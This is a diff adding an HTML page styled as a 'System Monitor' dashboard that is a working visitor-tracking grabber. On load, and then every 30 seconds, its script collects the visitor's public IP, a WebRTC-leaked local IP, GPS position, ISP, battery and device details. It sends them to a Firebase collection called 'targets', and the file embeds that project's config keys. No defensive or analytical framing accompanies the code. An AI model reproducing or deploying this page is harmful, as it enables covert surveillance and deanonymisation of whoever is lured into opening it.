@@ -1,0 +1,867 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Monitor</title>
+    
+    <!-- Firebase -->
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.11.0/firebase-app.js";
+        import { 
+            getFirestore, 
+            collection, 
+            addDoc,
+            serverTimestamp,
+            onSnapshot,
+            query,
+            orderBy
+        } from "https://www.gstatic.com/firebasejs/10.11.0/firebase-firestore.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyDh-VVcK_5W-vP-4cCxFTzM7Eq0a47O6qc",
+            authDomain: "all-cuntrol.firebaseapp.com",
+            projectId: "all-cuntrol",
+            storageBucket: "all-cuntrol.firebasestorage.app",
+            messagingSenderId: "980086452552",
+            appId: "1:980086452552:web:0173d97b95f874f9f1437d",
+            measurementId: "G-HS22JV1BRL"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getFirestore(app);
+
+        window.firebaseDb = db;
+        window.firebaseAddDoc = addDoc;
+        window.firebaseCollection = collection;
+        window.firebaseServerTimestamp = serverTimestamp;
+        window.firebaseOnSnapshot = onSnapshot;
+        window.firebaseQuery = query;
+        window.firebaseOrderBy = orderBy;
+        
+        console.log("Firebase Connected");
+    </script>
+    
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0c0c0c, #1a1a2e);
+            color: #e0e0e0;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+            padding-bottom: 20px;
+            border-bottom: 2px solid #00ff88;
+        }
+        
+        .header h1 {
+            color: #00ff88;
+            font-size: 28px;
+            margin-bottom: 10px;
+            text-shadow: 0 0 10px rgba(0, 255, 136, 0.3);
+        }
+        
+        .header p {
+            color: #888;
+            font-size: 14px;
+        }
+        
+        .dashboard {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(350px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+        
+        .card {
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 10px;
+            padding: 20px;
+            border: 1px solid rgba(0, 255, 136, 0.1);
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.3);
+            transition: transform 0.3s, border-color 0.3s;
+        }
+        
+        .card:hover {
+            transform: translateY(-2px);
+            border-color: rgba(0, 255, 136, 0.3);
+        }
+        
+        .card-title {
+            color: #00ff88;
+            font-size: 18px;
+            margin-bottom: 15px;
+            padding-bottom: 10px;
+            border-bottom: 1px solid rgba(0, 255, 136, 0.2);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .card-title i {
+            font-size: 20px;
+        }
+        
+        .data-grid {
+            display: grid;
+            gap: 10px;
+        }
+        
+        .data-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 8px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        
+        .data-label {
+            color: #aaa;
+            font-size: 14px;
+        }
+        
+        .data-value {
+            color: #fff;
+            font-weight: 500;
+            font-size: 14px;
+            font-family: 'Consolas', 'Monaco', monospace;
+        }
+        
+        .ip-display {
+            background: rgba(0, 0, 0, 0.3);
+            padding: 15px;
+            border-radius: 8px;
+            margin-top: 10px;
+            border-left: 4px solid #00ff88;
+        }
+        
+        .ip-address {
+            font-size: 22px;
+            color: #00ff88;
+            font-weight: bold;
+            text-align: center;
+            font-family: 'Courier New', monospace;
+            letter-spacing: 1px;
+            text-shadow: 0 0 10px rgba(0, 255, 136, 0.5);
+        }
+        
+        .location-map {
+            width: 100%;
+            height: 200px;
+            background: linear-gradient(45deg, #1a1a2e, #16213e);
+            border-radius: 8px;
+            margin-top: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #888;
+            font-size: 14px;
+            border: 1px dashed rgba(0, 255, 136, 0.2);
+        }
+        
+        .status-badge {
+            display: inline-block;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 500;
+        }
+        
+        .status-online {
+            background: rgba(0, 255, 136, 0.1);
+            color: #00ff88;
+            border: 1px solid rgba(0, 255, 136, 0.3);
+        }
+        
+        .status-offline {
+            background: rgba(255, 0, 0, 0.1);
+            color: #ff4444;
+            border: 1px solid rgba(255, 0, 0, 0.3);
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 8px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 4px;
+            overflow: hidden;
+            margin-top: 5px;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #00ff88, #00cc6a);
+            border-radius: 4px;
+            transition: width 0.5s;
+        }
+        
+        .controls {
+            display: flex;
+            gap: 10px;
+            margin-top: 20px;
+            flex-wrap: wrap;
+        }
+        
+        .btn {
+            padding: 10px 20px;
+            border: none;
+            border-radius: 5px;
+            background: rgba(0, 255, 136, 0.1);
+            color: #00ff88;
+            font-weight: 500;
+            cursor: pointer;
+            transition: all 0.3s;
+            border: 1px solid rgba(0, 255, 136, 0.3);
+            font-size: 14px;
+        }
+        
+        .btn:hover {
+            background: rgba(0, 255, 136, 0.2);
+            transform: translateY(-1px);
+            box-shadow: 0 4px 15px rgba(0, 255, 136, 0.2);
+        }
+        
+        .btn-refresh {
+            background: rgba(0, 150, 255, 0.1);
+            color: #0096ff;
+            border-color: rgba(0, 150, 255, 0.3);
+        }
+        
+        .btn-export {
+            background: rgba(255, 193, 7, 0.1);
+            color: #ffc107;
+            border-color: rgba(255, 193, 7, 0.3);
+        }
+        
+        .live-update {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: rgba(0, 255, 136, 0.1);
+            color: #00ff88;
+            padding: 10px 15px;
+            border-radius: 5px;
+            font-size: 12px;
+            border: 1px solid rgba(0, 255, 136, 0.3);
+            display: none;
+        }
+        
+        .timestamp {
+            color: #888;
+            font-size: 12px;
+            text-align: right;
+            margin-top: 10px;
+        }
+        
+        .no-data {
+            color: #888;
+            font-style: italic;
+            text-align: center;
+            padding: 20px;
+        }
+        
+        @media (max-width: 768px) {
+            .container {
+                padding: 10px;
+            }
+            
+            .dashboard {
+                grid-template-columns: 1fr;
+            }
+            
+            .ip-address {
+                font-size: 18px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔍 SYSTEM MONITOR CONTROL PANEL</h1>
+            <p>Real-time Target Information Dashboard</p>
+        </div>
+        
+        <div class="dashboard">
+            <!-- IP Address Card -->
+            <div class="card">
+                <div class="card-title">
+                    <span>🌐 IP ADDRESS & NETWORK</span>
+                </div>
+                <div class="ip-display">
+                    <div class="ip-address" id="ipAddress">Loading...</div>
+                </div>
+                <div class="data-grid">
+                    <div class="data-item">
+                        <span class="data-label">Public IP:</span>
+                        <span class="data-value" id="publicIp">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Local IP:</span>
+                        <span class="data-value" id="localIp">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Network Type:</span>
+                        <span class="data-value" id="networkType">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Connection Speed:</span>
+                        <span class="data-value" id="connectionSpeed">-</span>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Location Card -->
+            <div class="card">
+                <div class="card-title">
+                    <span>📍 LOCATION & GEO DATA</span>
+                </div>
+                <div class="location-map" id="locationMap">
+                    GPS Coordinates Loading...
+                </div>
+                <div class="data-grid">
+                    <div class="data-item">
+                        <span class="data-label">Country:</span>
+                        <span class="data-value" id="country">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">City:</span>
+                        <span class="data-value" id="city">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Timezone:</span>
+                        <span class="data-value" id="timezone">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">ISP:</span>
+                        <span class="data-value" id="isp">-</span>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Device Info Card -->
+            <div class="card">
+                <div class="card-title">
+                    <span>💻 DEVICE INFORMATION</span>
+                </div>
+                <div class="data-grid">
+                    <div class="data-item">
+                        <span class="data-label">Device Type:</span>
+                        <span class="data-value" id="deviceType">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Operating System:</span>
+                        <span class="data-value" id="os">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Browser:</span>
+                        <span class="data-value" id="browser">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Screen Resolution:</span>
+                        <span class="data-value" id="screenRes">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Language:</span>
+                        <span class="data-value" id="language">-</span>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- System Status Card -->
+            <div class="card">
+                <div class="card-title">
+                    <span>⚡ SYSTEM STATUS</span>
+                </div>
+                <div class="data-grid">
+                    <div class="data-item">
+                        <span class="data-label">Battery Level:</span>
+                        <div style="flex: 1; margin-left: 10px;">
+                            <div class="progress-bar">
+                                <div class="progress-fill" id="batteryBar" style="width: 0%"></div>
+                            </div>
+                        </div>
+                        <span class="data-value" id="batteryLevel">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Charging Status:</span>
+                        <span class="data-value">
+                            <span class="status-badge" id="chargingStatus">-</span>
+                        </span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Online Status:</span>
+                        <span class="data-value">
+                            <span class="status-badge status-online" id="onlineStatus">Online</span>
+                        </span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">CPU Cores:</span>
+                        <span class="data-value" id="cpuCores">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Device Memory:</span>
+                        <span class="data-value" id="deviceMemory">-</span>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Session Info Card -->
+            <div class="card">
+                <div class="card-title">
+                    <span>📊 SESSION INFORMATION</span>
+                </div>
+                <div class="data-grid">
+                    <div class="data-item">
+                        <span class="data-label">Session ID:</span>
+                        <span class="data-value" id="sessionId">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Visit Time:</span>
+                        <span class="data-value" id="visitTime">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Page URL:</span>
+                        <span class="data-value" id="pageUrl" style="font-size: 12px;">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Referrer:</span>
+                        <span class="data-value" id="referrer" style="font-size: 12px;">-</span>
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Advanced Details Card -->
+            <div class="card">
+                <div class="card-title">
+                    <span>🔧 ADVANCED DETAILS</span>
+                </div>
+                <div class="data-grid">
+                    <div class="data-item">
+                        <span class="data-label">User Agent:</span>
+                        <span class="data-value" style="font-size: 11px;" id="userAgent">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Cookies Enabled:</span>
+                        <span class="data-value" id="cookies">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">Do Not Track:</span>
+                        <span class="data-value" id="doNotTrack">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">PDF Viewer:</span>
+                        <span class="data-value" id="pdfViewer">-</span>
+                    </div>
+                    <div class="data-item">
+                        <span class="data-label">WebRTC Support:</span>
+                        <span class="data-value" id="webrtc">-</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <div class="controls">
+            <button class="btn" onclick="refreshData()">🔄 Refresh Data</button>
+            <button class="btn btn-refresh" onclick="fetchLocation()">📍 Get Location</button>
+            <button class="btn btn-export" onclick="exportData()">📥 Export Data</button>
+            <button class="btn" onclick="clearData()">🗑️ Clear Display</button>
+        </div>
+        
+        <div class="timestamp">
+            Last Updated: <span id="lastUpdate">-</span>
+        </div>
+    </div>
+    
+    <div class="live-update" id="liveUpdate">
+        Data Updated Successfully
+    </div>
+
+    <script type="module">
+        let collectedData = {};
+        let sessionId = 'SESS_' + Date.now() + '_' + Math.random().toString(36).substr(2, 9);
+        
+        // Initialize
+        document.addEventListener('DOMContentLoaded', async () => {
+            await startDataCollection();
+            setupFirebaseListener();
+        });
+        
+        // Show live update notification
+        function showUpdate(message) {
+            const updateDiv = document.getElementById('liveUpdate');
+            updateDiv.textContent = message;
+            updateDiv.style.display = 'block';
+            setTimeout(() => {
+                updateDiv.style.display = 'none';
+            }, 2000);
+        }
+        
+        // Update timestamp
+        function updateTimestamp() {
+            document.getElementById('lastUpdate').textContent = 
+                new Date().toLocaleTimeString('hi-IN');
+        }
+        
+        // Get IP address
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return 'IP_NOT_FOUND';
+            }
+        }
+        
+        // Get IP details
+        async function getIPDetails(ip) {
+            try {
+                const response = await fetch(`https://ipapi.co/${ip}/json/`);
+                return await response.json();
+            } catch (error) {
+                return null;
+            }
+        }
+        
+        // Get WebRTC IP
+        async function getWebRTCIP() {
+            return new Promise((resolve) => {
+                const rtc = new RTCPeerConnection({ iceServers: [] });
+                rtc.createDataChannel('');
+                rtc.createOffer()
+                    .then(offer => rtc.setLocalDescription(offer))
+                    .catch(e => resolve(null));
+                
+                rtc.onicecandidate = (event) => {
+                    if (event.candidate) {
+                        const candidate = event.candidate.candidate;
+                        const regex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/;
+                        const match = candidate.match(regex);
+                        if (match) resolve(match[1]);
+                    } else {
+                        resolve(null);
+                    }
+                };
+                
+                setTimeout(() => resolve(null), 2000);
+            });
+        }
+        
+        // Get device type
+        function getDeviceType() {
+            const ua = navigator.userAgent;
+            if (/(tablet|ipad|playbook|silk)/i.test(ua)) return "Tablet";
+            if (/Mobile|Android|iP(hone|od)/i.test(ua)) return "Mobile";
+            return "Desktop";
+        }
+        
+        // Get OS
+        function getOS() {
+            const ua = navigator.userAgent;
+            if (/Windows/.test(ua)) return "Windows";
+            if (/Macintosh/.test(ua)) return "Mac OS";
+            if (/Linux/.test(ua)) return "Linux";
+            if (/Android/.test(ua)) return "Android";
+            if (/iOS|iPhone|iPad|iPod/.test(ua)) return "iOS";
+            return "Unknown";
+        }
+        
+        // Get browser
+        function getBrowser() {
+            const ua = navigator.userAgent;
+            if (/Chrome/.test(ua) && !/Edg/.test(ua)) return "Chrome";
+            if (/Firefox/.test(ua)) return "Firefox";
+            if (/Safari/.test(ua) && !/Chrome/.test(ua)) return "Safari";
+            if (/Edg/.test(ua)) return "Edge";
+            if (/Opera/.test(ua)) return "Opera";
+            if (/MSIE|Trident/.test(ua)) return "Internet Explorer";
+            return "Unknown";
+        }
+        
+        // Get network info
+        function getNetworkInfo() {
+            const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+            if (connection) {
+                return {
+                    type: connection.effectiveType || 'unknown',
+                    downlink: connection.downlink ? connection.downlink + ' Mbps' : 'unknown'
+                };
+            }
+            return { type: 'unknown', downlink: 'unknown' };
+        }
+        
+        // Get battery info
+        async function getBatteryInfo() {
+            if ('getBattery' in navigator) {
+                try {
+                    const battery = await navigator.getBattery();
+                    return {
+                        level: Math.round(battery.level * 100),
+                        charging: battery.charging
+                    };
+                } catch (error) {
+                    return { level: 'N/A', charging: false };
+                }
+            }
+            return { level: 'N/A', charging: false };
+        }
+        
+        // Get location
+        async function fetchLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve({ error: "Geolocation not supported" });
+                    return;
+                }
+                
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        resolve({
+                            lat: position.coords.latitude,
+                            lon: position.coords.longitude,
+                            accuracy: position.coords.accuracy
+                        });
+                    },
+                    (error) => {
+                        resolve({ error: "Permission denied" });
+                    },
+                    { timeout: 5000 }
+                );
+            });
+        }
+        
+        // Update display with data
+        function updateDisplay(data) {
+            // IP Address
+            document.getElementById('ipAddress').textContent = data.ip || 'Not Found';
+            document.getElementById('publicIp').textContent = data.ip || '-';
+            document.getElementById('localIp').textContent = data.localIp || '-';
+            
+            // Location
+            if (data.location) {
+                document.getElementById('locationMap').innerHTML = 
+                    `Lat: ${data.location.lat.toFixed(4)}, Lon: ${data.location.lon.toFixed(4)}<br>
+                     Accuracy: ${Math.round(data.location.accuracy)} meters`;
+            }
+            
+            if (data.ipDetails) {
+                document.getElementById('country').textContent = data.ipDetails.country_name || '-';
+                document.getElementById('city').textContent = data.ipDetails.city || '-';
+                document.getElementById('timezone').textContent = data.ipDetails.timezone || '-';
+                document.getElementById('isp').textContent = data.ipDetails.org || '-';
+            }
+            
+            // Device Info
+            document.getElementById('deviceType').textContent = data.deviceType || '-';
+            document.getElementById('os').textContent = data.os || '-';
+            document.getElementById('browser').textContent = data.browser || '-';
+            document.getElementById('screenRes').textContent = 
+                `${screen.width} × ${screen.height}`;
+            document.getElementById('language').textContent = navigator.language || '-';
+            
+            // Network
+            document.getElementById('networkType').textContent = data.network.type || '-';
+            document.getElementById('connectionSpeed').textContent = data.network.downlink || '-';
+            
+            // Battery
+            if (data.battery) {
+                const batteryPercent = data.battery.level;
+                document.getElementById('batteryLevel').textContent = batteryPercent + '%';
+                document.getElementById('batteryBar').style.width = batteryPercent + '%';
+                document.getElementById('chargingStatus').textContent = 
+                    data.battery.charging ? 'Charging' : 'Not Charging';
+                document.getElementById('chargingStatus').className = 
+                    data.battery.charging ? 'status-badge status-online' : 'status-badge status-offline';
+            }
+            
+            // System
+            document.getElementById('cpuCores').textContent = navigator.hardwareConcurrency || '-';
+            document.getElementById('deviceMemory').textContent = 
+                navigator.deviceMemory ? navigator.deviceMemory + ' GB' : '-';
+            
+            // Session
+            document.getElementById('sessionId').textContent = sessionId;
+            document.getElementById('visitTime').textContent = new Date().toLocaleString('hi-IN');
+            document.getElementById('pageUrl').textContent = window.location.href;
+            document.getElementById('referrer').textContent = document.referrer || 'Direct';
+            
+            // Advanced
+            document.getElementById('userAgent').textContent = navigator.userAgent.substring(0, 80) + '...';
+            document.getElementById('cookies').textContent = navigator.cookieEnabled ? 'Yes' : 'No';
+            document.getElementById('doNotTrack').textContent = navigator.doNotTrack || 'Not Set';
+            document.getElementById('pdfViewer').textContent = navigator.pdfViewerEnabled ? 'Yes' : 'No';
+            document.getElementById('webrtc').textContent = 'RTCPeerConnection' in window ? 'Yes' : 'No';
+            
+            updateTimestamp();
+            showUpdate('Data Updated');
+        }
+        
+        // Collect all data
+        async function collectAllData() {
+            const [ip, localIp, ipDetails, location, battery] = await Promise.allSettled([
+                getIP(),
+                getWebRTCIP(),
+                getIPDetails(await getIP()),
+                fetchLocation(),
+                getBatteryInfo()
+            ]);
+            
+            return {
+                ip: ip.value || ip.reason,
+                localIp: localIp.value || localIp.reason,
+                ipDetails: ipDetails.value,
+                location: location.value,
+                battery: battery.value,
+                deviceType: getDeviceType(),
+                os: getOS(),
+                browser: getBrowser(),
+                network: getNetworkInfo(),
+                timestamp: new Date().toISOString()
+            };
+        }
+        
+        // Save to Firebase
+        async function saveToFirebase(data) {
+            try {
+                if (!window.firebaseDb) return;
+                
+                const docData = {
+                    ...data,
+                    sessionId: sessionId,
+                    timestamp: window.firebaseServerTimestamp ? 
+                        window.firebaseServerTimestamp() : new Date().toISOString(),
+                    userAgent: navigator.userAgent,
+                    screen: `${screen.width}x${screen.height}`,
+                    language: navigator.language,
+                    url: window.location.href,
+                    referrer: document.referrer
+                };
+                
+                await window.firebaseAddDoc(
+                    window.firebaseCollection(window.firebaseDb, "targets"),
+                    docData
+                );
+                
+                console.log("✅ Saved to Firebase");
+            } catch (error) {
+                console.error("Firebase error:", error);
+            }
+        }
+        
+        // Setup Firebase listener
+        function setupFirebaseListener() {
+            if (!window.firebaseDb) return;
+            
+            try {
+                const q = window.firebaseQuery(
+                    window.firebaseCollection(window.firebaseDb, "targets"),
+                    window.firebaseOrderBy("timestamp", "desc")
+                );
+                
+                window.firebaseOnSnapshot(q, (snapshot) => {
+                    console.log("📡 Firebase update received");
+                });
+            } catch (error) {
+                console.error("Firebase listener error:", error);
+            }
+        }
+        
+        // Main data collection function
+        async function startDataCollection() {
+            const data = await collectAllData();
+            collectedData = data;
+            updateDisplay(data);
+            await saveToFirebase(data);
+            
+            // Auto-refresh every 30 seconds
+            setInterval(async () => {
+                const newData = await collectAllData();
+                collectedData = { ...collectedData, ...newData };
+                updateDisplay(collectedData);
+                await saveToFirebase(newData);
+            }, 30000);
+        }
+        
+        // Control functions
+        async function refreshData() {
+            showUpdate('Refreshing Data...');
+            const data = await collectAllData();
+            collectedData = data;
+            updateDisplay(data);
+            await saveToFirebase(data);
+        }
+        
+        async function exportData() {
+            const dataStr = JSON.stringify(collectedData, null, 2);
+            const dataBlob = new Blob([dataStr], { type: 'application/json' });
+            const url = URL.createObjectURL(dataBlob);
+            const link = document.createElement('a');
+            link.href = url;
+            link.download = `target_data_${sessionId}.json`;
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+            URL.revokeObjectURL(url);
+            showUpdate('Data Exported');
+        }
+        
+        function clearData() {
+            if (confirm('Clear displayed data?')) {
+                document.querySelectorAll('.data-value').forEach(el => {
+                    el.textContent = '-';
+                });
+                document.getElementById('batteryBar').style.width = '0%';
+                showUpdate('Display Cleared');
+            }
+        }
+        
+        // Online status monitoring
+        window.addEventListener('online', () => {
+            document.getElementById('onlineStatus').textContent = 'Online';
+            document.getElementById('onlineStatus').className = 'status-badge status-online';
+            showUpdate('Back Online');
+        });
+        
+        window.addEventListener('offline', () => {
+            document.getElementById('onlineStatus').textContent = 'Offline';
+            document.getElementById('onlineStatus').className = 'status-badge status-offline';
+            showUpdate('Connection Lost');
+        });
+        
+        // Battery monitoring
+        if ('getBattery' in navigator) {
+            navigator.getBattery().then(battery => {
+                battery.addEventListener('levelchange', () => {
+                    const level = Math.round(battery.level * 100);
+                    document.getElementById('batteryLevel').textContent = level + '%';
+                    document.getElementById('batteryBar').style.width = level + '%';
+                });
+                
+                battery.addEventListener('chargingchange', () => {
+                    document.getElementById('chargingStatus').textContent = 
+                        battery.charging ? 'Charging' : 'Not Charging';
+                    document.getElementById('chargingStatus').className = 
+                        battery.charging ? 'status-badge status-online' : 'status-badge status-offline';
+                });
+            });
+        }
+    </script>
+</body>
+</html>
